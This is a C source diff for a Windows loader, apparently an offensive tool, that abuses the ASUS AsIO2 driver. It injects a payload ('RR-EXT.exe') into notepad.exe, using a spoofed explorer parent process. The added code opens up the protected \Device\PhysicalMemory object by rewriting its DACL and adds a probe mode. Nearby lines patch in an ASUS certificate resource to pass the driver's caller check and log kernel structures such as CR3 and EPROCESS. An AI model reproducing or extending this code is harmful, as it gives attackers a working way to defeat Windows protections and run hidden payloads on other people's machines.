@@ -26,6 +26,8 @@
 #include "mpnotify_patch.h"
 #include "rammap.h"
 #include "ntkrnldata.h"
+#include "probe.h"
+#include "physmem_dacl.h"
 #include "../common/params.h"
 
 typedef LONG NTSTATUS;
@@ -155,7 +157,7 @@ static HANDLE open_host_with_explorer_parent(PROCESS_INFORMATION* pi,
 int wmain(int argc, wchar_t** argv) {
     setvbuf(stdout, NULL, _IONBF, 0);
     const wchar_t* target_name = L"notepad.exe";
-    const wchar_t* payload_path = L"payload.bin";
+    const wchar_t* payload_path = L"RR-EXT.exe";
     int do_write = 1;
     int keep = 0;
     for (int i = 1; i < argc; i++) {
@@ -167,6 +169,11 @@ int wmain(int argc, wchar_t** argv) {
             do_write = 0;
         else if (_wcsicmp(argv[i], L"--keep") == 0)
             keep = 1;
+        else if (_wcsicmp(argv[i], L"--probe") == 0) {
+            if (robrun_ensure_asio2() != 0) return 1;
+            robrun_ensure_physmem_dacl();
+            return run_probe();
+        }
     }
     printf("ROBRUN_LOADER_START target=%ls\n", target_name);
 
@@ -176,6 +183,13 @@ int wmain(int argc, wchar_t** argv) {
         return 1;
     }
     printf("ROBRUN_DRIVER_OK=1\n");
+
+    /* 1b. make \Device\PhysicalMemory openable (deny-all DACL on new builds) */
+    if (robrun_ensure_physmem_dacl() != 0) {
+        printf("ROBRUN_PHYSMEM_FAIL=1\n");
+        return 1;
+    }
+    printf("ROBRUN_PHYSMEM_OK=1\n");
 
     /* 1b. make the host image pass AsIO2's caller gate (ASUSCERT resource) */
     if (robrun_ensure_mpnotify_asuscert() != 0) {
@@ -351,8 +365,9 @@ int wmain(int argc, wchar_t** argv) {
                                     &out, sizeof(out), &r) && r == sizeof(out);
         if (ok) {
             if (out.out_status != last_stage) {
-                printf("ROBRUN_STAGE=%lu pairs=%lu peb=%llX ldr=%llX first=%llX f0=%llX pat=",
+                printf("ROBRUN_STAGE=%lu pairs=%lu crc=%lX peb=%llX ldr=%llX first=%llX f0=%llX pat=",
                        out.out_status, out.out_ioctl_pairs,
+                       out.out_read_crc,
                        (unsigned long long)out.out_self_cr3,
                        (unsigned long long)out.out_target_cr3,
                        (unsigned long long)out.out_target_eproc,
